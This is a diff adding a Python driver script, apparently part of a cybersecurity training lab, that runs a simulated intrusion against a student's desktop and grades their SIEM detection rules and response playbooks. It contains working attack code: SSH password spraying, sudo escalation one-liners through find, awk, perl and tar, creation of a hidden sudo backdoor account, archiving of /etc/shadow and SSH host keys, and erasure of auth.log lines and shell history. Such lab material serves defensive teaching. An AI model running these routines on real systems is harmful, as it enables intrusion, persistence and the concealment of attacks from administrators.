@@ -1,0 +1,604 @@
+#!/usr/bin/env python3
+# SIEM lab attack driver. Rendered at build time by the hb_siem generator and run
+# as root on the hackerbot server by each attack's pre_shell: chain.py STAGE.
+#
+# Stages 1-6 are the kill chain (brute force, discovery, sudo escalation,
+# persistence, staging, covering tracks), all from one extra IP address on this
+# server, as the victim account over SSH with a password.
+# Stages 7-9 run in two steps: the first 'ready' launches an attack from a
+# random address, the next 'ready' checks the SIEM (and, for 9, the desktop).
+#
+# Output: one or more lines that start with a [tag]. The bot's conditions match
+# the tags; the rest of the line is shown to the student when not suppressed.
+import concurrent.futures
+import fcntl
+import json
+import os
+import random
+import socket
+import subprocess
+import sys
+import time
+
+DESKTOP = <%= $desktop_ip.to_json %>
+SIEM = <%= $siem_ip.to_json %>
+PREFIX = <%= $prefix.to_json %>
+KEY = '/opt/hackerbot/keys/id_rsa'
+STATE = '/root/siem_chain'
+ES_API = '/usr/local/sbin/secgen-es-api'
+
+VICTIM = <%= $victim_user.to_json %>
+VICTIM_PW = <%= $victim_password.to_json %>
+WRONG_GUESSES = <%= $wrong_guesses.to_json %>
+CHAIN_IP = <%= $chain_ip.to_json %>
+SUDO_PROGRAM = <%= $sudo_program.to_json %>
+BACKDOOR = <%= $backdoor_user.to_json %>
+BACKDOOR_PW = <%= $backdoor_password.to_json %>
+ARCHIVE = <%= $archive.to_json %>
+TAMPER_TOOL = <%= $tamper_tool.to_json %>
+ADMIN = <%= $admin_user.to_json %>
+ADMIN_TYPOS = <%= $admin_typos.to_json %>
+MALICIOUS_IPS = <%= $malicious_ips.to_json %>
+SCANNER_IP = <%= $scanner_ip.to_json %>
+
+SPRAY_USERS = ['root', 'admin', 'test', 'ubuntu', 'pi', 'oracle', 'postgres', 'git', 'user', 'support']
+SPRAY_PASSWORDS = ['123456', 'password', 'admin', 'root', 'qwerty', 'letmein', 'changeme', 'toor',
+                   'raspberry', 'welcome1', 'P@ssw0rd', 'abc123']
+# How long a launched detection attack stays checkable before the next 'ready' relaunches it.
+EXPIRY = 600
+# Attack 8: with the rule from attack 7 running every minute, an attack this old with no alert was missed.
+MISSED_AFTER = 180
+SSH_OPTS = ['-o', 'StrictHostKeyChecking=no', '-o', 'UserKnownHostsFile=/dev/null', '-o', 'LogLevel=ERROR',
+            '-o', 'ConnectTimeout=8']
+
+
+def out(tag, msg=''):
+    print(f'[{tag}] {msg}'.rstrip(), flush=True)
+
+
+# ---------------------------------------------------------------- local helpers
+
+def sh(args, **kw):
+    return subprocess.run(args, capture_output=True, text=True, **kw)
+
+
+class Alias:
+    """Adds a secondary address on the interface that reaches the desktop, for the attack's source."""
+
+    def __init__(self, ip):
+        self.ip = ip
+        self.added = False
+
+    def __enter__(self):
+        route = sh(['ip', '-o', 'route', 'get', DESKTOP]).stdout.split()
+        dev = route[route.index('dev') + 1]
+        plen = '24'
+        for line in sh(['ip', '-o', '-4', 'addr', 'show', 'dev', dev]).stdout.splitlines():
+            addr = line.split()[3]
+            if addr.startswith(PREFIX + '.'):
+                plen = addr.split('/')[1]
+        self.cidr = f'{self.ip}/{plen}'
+        self.dev = dev
+        self.added = sh(['ip', 'addr', 'add', self.cidr, 'dev', dev]).returncode == 0
+        time.sleep(0.5)
+        return self
+
+    def __exit__(self, *exc):
+        if self.added:
+            sh(['ip', 'addr', 'del', self.cidr, 'dev', self.dev])
+        return False
+
+
+def ssh_password(src, user, password, host=DESKTOP, script='', timeout=90):
+    """One password login from src (no keys). Returns (ok, output). One attempt = one 'Failed password'."""
+    os.makedirs(STATE, mode=0o700, exist_ok=True)
+    askpass = os.path.join(STATE, 'chain-askpass')
+    with open(askpass, 'w') as f:  # rewritten every time, so an old copy never lingers
+        f.write('#!/bin/sh\ncat "$CHAIN_PW_FILE"\n')
+    os.chmod(askpass, 0o700)
+    pw_file = os.path.join(STATE, f'pw.{os.getpid()}.{random.getrandbits(32):08x}')
+    fd = os.open(pw_file, os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
+    with os.fdopen(fd, 'w') as f:
+        f.write(password + '\n')
+    env = dict(os.environ, SSH_ASKPASS=askpass, SSH_ASKPASS_REQUIRE='force', DISPLAY='none',
+               CHAIN_PW_FILE=pw_file)
+    args = ['ssh', '-b', src] + SSH_OPTS + ['-o', 'PreferredAuthentications=password',
+                                             '-o', 'PubkeyAuthentication=no', '-o', 'NumberOfPasswordPrompts=1',
+                                             f'{user}@{host}', 'bash -s']
+    try:
+        p = subprocess.run(args, input=script, capture_output=True, text=True, env=env, timeout=timeout,
+                           start_new_session=True)
+        return p.returncode == 0, p.stdout + p.stderr
+    except subprocess.TimeoutExpired:
+        return False, 'timeout'
+    finally:
+        os.unlink(pw_file)
+
+
+def ssh_root(host, script, timeout=120):
+    """Run a script as root on a lab VM with the hackerbot key."""
+    args = ['ssh', '-i', KEY, '-o', 'BatchMode=yes'] + SSH_OPTS + [f'root@{host}', 'bash -s']
+    try:
+        p = subprocess.run(args, input=script, capture_output=True, text=True, timeout=timeout)
+        return p.returncode, p.stdout, p.stderr
+    except subprocess.TimeoutExpired:
+        return 255, '', 'timeout'
+
+
+def spray(src, attempts, users=None, passwords=None):
+    """Failed password logins from src, four at a time."""
+    users = users or SPRAY_USERS
+    passwords = passwords or SPRAY_PASSWORDS
+    jobs = [(random.choice(users), random.choice(passwords)) for _ in range(attempts)]
+    with concurrent.futures.ThreadPoolExecutor(4) as pool:
+        list(pool.map(lambda j: ssh_password(src, j[0], j[1], timeout=30), jobs))
+
+
+def tcp_open(src, host=DESKTOP, port=22, timeout=4):
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.settimeout(timeout)
+    try:
+        s.bind((src, 0))
+        s.connect((host, port))
+        return True
+    except OSError:
+        return False
+    finally:
+        s.close()
+
+
+def random_lab_ip(lo, hi, avoid=()):
+    while True:
+        ip = f'{PREFIX}.{random.randint(lo, hi)}'
+        if ip not in avoid:
+            return ip
+
+
+def state_path(name):
+    return os.path.join(STATE, name)
+
+
+def load(name):
+    try:
+        with open(state_path(name)) as f:
+            return json.load(f)
+    except (OSError, ValueError):
+        return None
+
+
+def save(name, data):
+    with open(state_path(name), 'w') as f:
+        json.dump(data, f)
+
+
+def clear(name):
+    try:
+        os.unlink(state_path(name))
+    except OSError:
+        pass
+
+
+# ---------------------------------------------------------------- SIEM queries
+
+def siem_time():
+    """The SIEM's clock (signals are stamped with it), as an ISO string, a few seconds early."""
+    rc, so, _ = ssh_root(SIEM, 'date -u -d "-5 seconds" +%Y-%m-%dT%H:%M:%SZ', timeout=30)
+    return so.strip() if rc == 0 and so.strip() else None
+
+
+def es(method, path, body=None):
+    """Elasticsearch through the root-only helper on the SIEM. Returns (status, json_or_None)."""
+    if body is None:
+        script = f"{ES_API} {method} '{path}' 2>&1\n"
+    else:
+        script = f"{ES_API} {method} '{path}' /dev/stdin 2>&1 <<'CHAIN_JSON'\n{json.dumps(body)}\nCHAIN_JSON\n"
+    rc, so, se = ssh_root(SIEM, script, timeout=60)
+    if rc == 255:
+        return 'unreachable', None
+    if rc != 0:
+        return 'error', so + se
+    try:
+        return 'ok', json.loads(so)
+    except ValueError:
+        return 'error', so
+
+
+# Field paths that describe the host the event came from or the rule itself:
+# never treat a value there as the attack's source.
+SKIP_PREFIXES = ('host.', 'agent.', 'ecs.', 'observer.', 'destination.', 'server.', 'cloud.', 'event.',
+                 'signal.rule.', 'signal.parent', 'signal.ancestors', 'signal.original_event', 'log.', 'input.')
+
+
+def leaves(obj, path=''):
+    if isinstance(obj, dict):
+        for k, v in obj.items():
+            yield from leaves(v, f'{path}.{k}' if path else k)
+    elif isinstance(obj, list):
+        for v in obj:
+            yield from leaves(v, path)
+    elif obj is not None:
+        yield path, str(obj)
+
+
+def mentions(hit, values):
+    return any(v in values for p, v in leaves(hit.get('_source', {})) if not p.startswith(SKIP_PREFIXES))
+
+
+def signals_since(t0):
+    body = {'size': 500, 'sort': [{'@timestamp': 'desc'}],
+            'query': {'bool': {'filter': [{'range': {'@timestamp': {'gte': t0}}},
+                                          {'term': {'signal.rule.immutable': False}}]}}}
+    status, res = es('POST', '/.siem-signals-default/_search', body)
+    if status != 'ok':
+        return status, []
+    return 'ok', res.get('hits', {}).get('hits', [])
+
+
+def report_es_problem(status):
+    if status == 'unreachable':
+        out('siem-unreachable', f'I could not reach the SIEM server ({SIEM}) over SSH.')
+    else:
+        out('no-signals-index', 'There is no detection signals index yet: open the Security app in Kibana '
+                                'once, then create your rule.')
+
+
+# ---------------------------------------------------------------- kill chain (1-6)
+
+def as_root_script(payload):
+    """A victim-side script that writes payload to a file and runs it as root through the sudo rule."""
+    runner = '/bin/sh /tmp/.u'
+    via = {
+        'find': f"sudo find /etc/hostname -exec {runner} \\;",
+        'awk': f"sudo awk 'BEGIN {{system(\"{runner}\")}}'",
+        'perl': f"sudo perl -e 'system(\"{runner}\")'",
+        'env': f"sudo env {runner}",
+        'tar': f"sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec='{runner}'",
+        'python3': f"sudo python3 -c 'import os; os.system(\"{runner}\")'",
+    }[os.path.basename(SUDO_PROGRAM)]
+    return (f"cd /tmp\ncat > /tmp/.u <<'CHAIN_EOF'\n{payload}\nCHAIN_EOF\n"
+            f"{via} </dev/null\nrm -f /tmp/.u\n")
+
+
+def victim_session(script):
+    with Alias(CHAIN_IP):
+        return ssh_password(CHAIN_IP, VICTIM, VICTIM_PW, script=script)
+
+
+def need_stage1():
+    if not os.path.exists(state_path('stage1')):
+        out('need-stage1', 'The attacker has not broken in yet: go back to attack 1 (goto 1) and say ready.')
+        return True
+    return False
+
+
+def stage1():
+    rc, so, se = ssh_root(DESKTOP, 'auditbeat show auditd-rules 2>&1', timeout=60)
+    if rc == 255:
+        out('unreachable', f'I could not reach your desktop ({DESKTOP}) over SSH.')
+        return
+    if 'execve' not in so:
+        out('need-audit', 'Auditbeat on your desktop has no rule for execve, so the SIEM will not see '
+                          'which programs the attacker runs. Add the exec rule from the lab sheet, restart '
+                          'auditbeat, then say ready.')
+        return
+    with Alias(CHAIN_IP):
+        guesses = list(WRONG_GUESSES)
+        with concurrent.futures.ThreadPoolExecutor(4) as pool:
+            list(pool.map(lambda pw: ssh_password(CHAIN_IP, VICTIM, pw, timeout=30), guesses))
+        time.sleep(1)
+        ok, text = ssh_password(CHAIN_IP, VICTIM, VICTIM_PW, script='id\n')
+    if not ok or 'uid=' not in text:
+        out('login-failed', f'The brute force did not get in: the target account could not log in over SSH.')
+        return
+    save('stage1', {'time': time.time()})
+    out('stage-done')
+
+
+def stage2():
+    if need_stage1():
+        return
+    ok, text = victim_session('id\nhostname\nuname -a\ncat /etc/passwd >/dev/null\nsudo -n -l\nls -la ~\n'
+                              'ps aux >/dev/null\nip addr >/dev/null\n')
+    out('stage-done' if ok else 'login-failed', '' if ok else 'The attacker could not log back in.')
+
+
+def run_root_stage(payload, marker):
+    if need_stage1():
+        return
+    ok, text = victim_session(as_root_script(payload))
+    if not ok:
+        out('login-failed', 'The attacker could not log back in.')
+    elif marker not in text:
+        out('escalation-failed', 'The attacker logged in but could not get root through sudo.')
+    else:
+        out('stage-done')
+
+
+def wipe(pattern, tag):
+    """Root-side lines that remove every auth.log line matching pattern, after a delay, with TAMPER_TOOL.
+
+    auth.log is rewritten in place (same file, so rsyslog and filebeat keep working). The wipe runs
+    detached and waits, so it also removes the lines sshd and sudo write as this session closes, and
+    filebeat has shipped them before they go (filebeat backs off up to 10 s between reads of an idle
+    file; a re-read after the rewrite adds no duplicates, as Logstash keys each line by its content).
+    tag keeps each stage's temporary files apart, as the next stage can start before this wipe runs.
+    """
+    w, l = f'/tmp/.w{tag}', f'/tmp/.l{tag}'
+    edit = {
+        'sed': f"sed -E '/{pattern}/d' /var/log/auth.log > {l}",
+        'perl': f"perl -ne 'print unless /{pattern}/' /var/log/auth.log > {l}",
+        'python3': ("python3 -c 'import re,sys; sys.stdout.writelines(l for l in open(\"/var/log/auth.log\") "
+                    f"if not re.search(r\"{pattern}\", l))' > {l}"),
+    }[TAMPER_TOOL]
+    return (f"cat > {w} <<'WIPE_EOF'\nsleep 12\n{edit}\ncat {l} > /var/log/auth.log\nrm -f {l} {w}\nWIPE_EOF\n"
+            f"setsid /bin/sh {w} </dev/null >/dev/null 2>&1 &\n")
+
+
+# Stages 3-5 quietly remove their sudo and account lines from the desktop's auth.log (the sshd lines
+# stay until stage 6, for its before-and-after grep), so the desktop's own log is no help from here on.
+QUIET = f'sudo:.*{VICTIM}|useradd|groupadd|usermod|userdel|chpasswd'
+
+
+def stage3():
+    run_root_stage(wipe(QUIET, 3) + 'id\nhead -c 0 /etc/shadow && echo CHAIN_ROOT_OK', 'CHAIN_ROOT_OK')
+
+
+def stage4():
+    # A system account (low UID, home outside /home), so it does not stand out in /home or a UID sort.
+    run_root_stage(
+        wipe(QUIET, 4) +
+        f"userdel -r {BACKDOOR} >/dev/null 2>&1\n"
+        f"useradd -r -m -d /var/lib/{BACKDOOR} -s /bin/bash -G sudo {BACKDOOR}\n"
+        f"echo '{BACKDOOR}:{BACKDOOR_PW}' | chpasswd\n"
+        f"id {BACKDOOR} >/dev/null && echo CHAIN_BACKDOOR_OK", 'CHAIN_BACKDOOR_OK')
+
+
+def stage5():
+    run_root_stage(
+        wipe(QUIET, 5) +
+        f"tar czf {ARCHIVE} /etc/passwd /etc/shadow /etc/ssh/ssh_host_*_key /home/{VICTIM} 2>/dev/null\n"
+        f"base64 {ARCHIVE} >/dev/null\nsleep 1\nrm -f {ARCHIVE}\necho CHAIN_STAGED_OK", 'CHAIN_STAGED_OK')
+
+
+def stage6():
+    run_root_stage(
+        wipe(f'{CHAIN_IP}|{VICTIM}', 6) +
+        f": > /home/{VICTIM}/.bash_history\nrm -f /root/.bash_history\necho CHAIN_CLEAN_OK", 'CHAIN_CLEAN_OK')
+
+
+# ---------------------------------------------------------------- detection (7, 8)
+
+def launch(name, extra):
+    t0 = siem_time()
+    if not t0:
+        out('siem-unreachable', f'I could not reach the SIEM server ({SIEM}) over SSH.')
+        return None
+    ip = random_lab_ip(150, 199, avoid=[CHAIN_IP])
+    data = {'ip': ip, 't0': t0, 'epoch': time.time()}
+    data.update(extra)
+    save(name, data)
+    return data
+
+
+def poll(t0, test, seconds=75):
+    """Re-query signals until test(hits) returns a verdict or time runs out."""
+    deadline = time.time() + seconds
+    while True:
+        status, hits = signals_since(t0)
+        if status != 'ok':
+            return status, None
+        verdict = test(hits)
+        if verdict or time.time() >= deadline:
+            return 'ok', verdict
+        time.sleep(10)
+
+
+def not_yet(name, data):
+    age = int(time.time() - data['epoch'])
+    if age > EXPIRY:
+        clear(name)
+        out('expired', f"Still no alert for {data['ip']}, {age // 60} minutes after the attack. "
+                       'Check your rule (enabled? the right index? its look-back time?). '
+                       'Say ready to launch a fresh attack.')
+    else:
+        out('waiting', f"No alert yet for the attack from {data['ip']} ({age} s ago). Rules run on a schedule: "
+                       'check your rule runs every minute, wait a little, then say ready to check again.')
+
+
+def stage7():
+    data = load('stage7')
+    if not data:
+        data = launch('stage7', {})
+        if not data:
+            return
+        data['ips'] = [data['ip']]
+        save('stage7', data)
+        with Alias(data['ip']):
+            spray(data['ip'], 10)
+        out('launched', f"Brute force launched from {data['ip']} against {DESKTOP}. Give your rule a minute "
+                        'or two to run, then say ready. The check can take over a minute, so wait for my reply.')
+        return
+    ips = data.get('ips') or [data['ip']]
+    status, verdict = poll(data['t0'], lambda hits: next((ip for ip in ips if any(mentions(h, {ip}) for h in hits)), None))
+    if status != 'ok':
+        report_es_problem(status)
+        return
+    if verdict:
+        clear('stage7')
+        out('detected', f"Your rule raised an alert for the brute force from {verdict}.")
+        return
+    # No alert. A rule only searches its own look-back window, so a rule made or changed after the attack may
+    # never see it: launch a fresh one rather than re-check the old one. An alert on any earlier launch still counts.
+    old = data['ip']
+    data['ip'] = random_lab_ip(150, 199, avoid=[CHAIN_IP] + ips[-10:])
+    data['ips'] = ips + [data['ip']]
+    data['epoch'] = time.time()
+    save('stage7', data)
+    with Alias(data['ip']):
+        spray(data['ip'], 10)
+    out('relaunched', f"No alert for the brute force from {old}. Your rule only searches the last few minutes "
+                      f"each time it runs, so I have launched a fresh brute force from {data['ip']}. Give your "
+                      'rule a minute or two to run, then say ready again.')
+
+
+def admin_typos():
+    script = ['set +e', 'A=$(mktemp); P=$(mktemp); chmod 700 $A; chmod 600 $P',
+              'printf \'#!/bin/sh\\ncat "$CHAIN_PW_FILE"\\n\' > $A']
+    for pw in ADMIN_TYPOS:
+        script.append(f"printf '%s\\n' '{pw}' > $P")
+        script.append(f"CHAIN_PW_FILE=$P SSH_ASKPASS=$A SSH_ASKPASS_REQUIRE=force DISPLAY=none setsid -w ssh "
+                      f"-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR "
+                      f"-o PreferredAuthentications=password -o PubkeyAuthentication=no "
+                      f"-o NumberOfPasswordPrompts=1 {ADMIN}@{DESKTOP} true </dev/null")
+    script.append('rm -f $A $P')
+    ssh_root(DESKTOP, '\n'.join(script) + '\n', timeout=180)
+
+
+def stage8():
+    data = load('stage8')
+    if not data:
+        data = launch('stage8', {})
+        if not data:
+            return
+        # The attacker guesses the administrator's own account, so excluding that user name lets it through.
+        with concurrent.futures.ThreadPoolExecutor(2) as pool:
+            admin = pool.submit(admin_typos)
+            with Alias(data['ip']):
+                spray(data['ip'], 10, users=[ADMIN])
+            admin.result()
+        out('launched', "A brute force and the administrator's typos have both run against your desktop. "
+                        'Say ready in a minute or two and I will check which of them your rule alerted on.')
+        return
+
+    def judge(hits):
+        attacker = [h for h in hits if mentions(h, {data['ip']})]
+        # The admin's typos come from the desktop itself. An alert that names the admin but not the
+        # attacker's address (a rule grouped by user name) also counts as alerting on the admin.
+        admin = any(mentions(h, {DESKTOP}) or (mentions(h, {ADMIN}) and h not in attacker) for h in hits)
+        if admin:
+            return 'false-positive'
+        if attacker:
+            return 'tuned'
+        return None
+
+    status, verdict = poll(data['t0'], judge)
+    if status != 'ok':
+        report_es_problem(status)
+    elif verdict == 'false-positive':
+        clear('stage8')
+        out('false-positive', "Your rule still alerted on the administrator's typos. "
+                              'Tune the rule, then say ready to run both again.')
+    elif verdict == 'tuned':
+        clear('stage8')
+        out('tuned', f"Alert for the attacker at {data['ip']}, and none for {ADMIN}.")
+    elif time.time() - data['epoch'] >= MISSED_AFTER:
+        clear('stage8')
+        out('missed', f"No alert for the brute force from {data['ip']}. Your rule may now be too narrow: "
+                      'look at what that attacker tried.')
+    else:
+        not_yet('stage8', data)
+
+
+# ---------------------------------------------------------------- SOAR (9)
+
+def stage9():
+    data = load('stage9')
+    if not data:
+        t0 = siem_time()
+        if not t0:
+            out('siem-unreachable', f'I could not reach the SIEM server ({SIEM}) over SSH.')
+            return
+        # Prefer an address a previous run has not already blocked, or its brute force never connects.
+        candidates = random.sample(MALICIOUS_IPS, len(MALICIOUS_IPS))
+        ip = candidates[0]
+        for c in candidates[:4]:
+            with Alias(c):
+                if tcp_open(c):
+                    ip = c
+                    break
+        data = {'ip': ip, 'scanner': SCANNER_IP, 't0': t0, 'epoch': time.time()}
+        save('stage9', data)
+        with Alias(data['ip']), Alias(data['scanner']):
+            with concurrent.futures.ThreadPoolExecutor(2) as pool:
+                a = pool.submit(spray, data['ip'], 10)
+                b = pool.submit(spray, data['scanner'], 8)
+                a.result()
+                b.result()
+        out('launched', f"Two brute forces launched against {DESKTOP}: from {data['ip']} and from "
+                        f"{data['scanner']}. Run your playbook; when it has dealt with the alerts, say ready.")
+        return
+
+    ip, scanner = data['ip'], data['scanner']
+    with Alias(ip), Alias(scanner):
+        blocked = not tcp_open(ip)
+        scanner_ok = tcp_open(scanner)
+    status, hits = signals_since(data['t0'])
+    if status != 'ok':
+        report_es_problem(status)
+        return
+    mine = [h for h in hits if mentions(h, {ip})]
+    if not mine:
+        if time.time() - data['epoch'] > EXPIRY:
+            clear('stage9')
+            out('no-signal', f'There is no alert for {ip} at all, so there was nothing for the playbook to act '
+                             'on. Check your detection rule is enabled, then say ready to attack again.')
+        else:
+            out('no-signal', f'There is no alert for {ip} yet. Wait for your rule to run, run the playbook, '
+                             'then say ready.')
+        return
+    # A threshold rule alerts again on each run while the attack is inside its look-back window, so an alert can
+    # arrive after the playbook has run. Only an open alert older than the newest handled one was missed.
+    def is_open(h):
+        return h['_source'].get('signal', {}).get('status') == 'open'
+
+    def ts(h):
+        return h['_source'].get('@timestamp', '')       # ISO 8601 UTC, so strings compare in time order
+
+    cutoff = max((ts(h) for h in mine if not is_open(h)), default=None)
+    still_open = [h for h in mine if is_open(h) and (cutoff is None or ts(h) <= cutoff)]
+    late = [h for h in mine if is_open(h) and cutoff is not None and ts(h) > cutoff]
+    status, cases = es('POST', '/.kibana/_search',
+                       {'size': 200, 'query': {'terms': {'type': ['cases', 'cases-comments']}}})
+    has_case = status == 'ok' and ip in json.dumps(cases)
+    problems = []
+    if not blocked:
+        problems.append(f'{ip} can still reach SSH on your desktop (not contained)')
+    if not scanner_ok:
+        problems.append(f'{scanner} is blocked too, but it is the authorised scanner in the threat intel list')
+    if still_open:
+        problems.append(f'the alert for {ip} is still open (set it to in-progress or closed)')
+    if not has_case:
+        problems.append(f'there is no case that mentions {ip}')
+    if problems:
+        out('incomplete', 'Not yet: ' + '; '.join(problems) + '. Fix the playbook, run it again, then say ready.')
+        return
+    clear('stage9')
+    note = ''
+    if late:
+        note = (f' Your rule has raised {len(late)} more alert(s) for {ip} since the playbook ran: a threshold rule '
+                'alerts again on every run while the attack is inside its look-back window, which is why real '
+                'playbooks run on a schedule.')
+    out('contained', f'{ip} is blocked, the scanner is not, the alert is handled and the case is open.' + note)
+
+
+def main():
+    os.makedirs(STATE, mode=0o700, exist_ok=True)
+    stages = {'1': stage1, '2': stage2, '3': stage3, '4': stage4, '5': stage5, '6': stage6,
+              '7': stage7, '8': stage8, '9': stage9}
+    if len(sys.argv) != 2 or sys.argv[1] not in stages:
+        out('usage', 'chain.py 1-9')
+        return
+    with open(state_path('lock'), 'w') as lock:
+        try:
+            fcntl.flock(lock, fcntl.LOCK_EX | fcntl.LOCK_NB)
+        except OSError:
+            out('busy', 'An attack is already running; wait for it to finish.')
+            return
+        try:
+            stages[sys.argv[1]]()
+        except Exception as e:  # keep the bot's conditions working on a crash
+            out('crashed', f'{type(e).__name__}: {e}')
+
+
+if __name__ == '__main__':
+    main()
